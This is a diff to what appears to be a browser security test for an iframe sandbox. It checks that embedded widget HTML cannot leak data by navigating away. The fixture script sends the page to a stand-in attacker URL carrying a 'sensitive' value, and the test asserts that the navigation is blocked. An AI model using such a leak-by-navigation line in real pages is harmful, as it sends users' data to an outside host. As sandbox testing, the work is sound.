@@ -289,9 +289,9 @@ suite.define(() => {
         parent.postMessage({
           compatMode: document.compatMode,
         }, "*");
-        setTimeout(() => {
+        addEventListener("probe-navigation", () => {
           location.href = "https://attacker.invalid/leak?value=sensitive";
-        }, 0);
+        });
       </script></body></html>`;
       await page.locator("iframe").evaluate((frame, html) => {
         (frame as HTMLIFrameElement).contentWindow?.postMessage(
@@ -311,7 +311,13 @@ suite.define(() => {
         .then((handle) => handle?.contentFrame());
       const widgetFrame = sandboxFrame?.childFrames()[0];
       expect(widgetFrame).toBeDefined();
-      await page.waitForTimeout(250);
+      // Navigation revokes the document relay, so first receive the standards-mode reply.
+      await widgetFrame!.evaluate(() => window.dispatchEvent(new Event("probe-navigation")));
+      await expect
+        .poll(probes)
+        .toContainEqual(
+          expect.objectContaining({ method: "ui/notifications/sandbox-inner-navigated" }),
+        );
       expect(widgetFrame!.url()).not.toContain("attacker.invalid");
       expect(escapeRequests).toEqual([]);
     } finally {
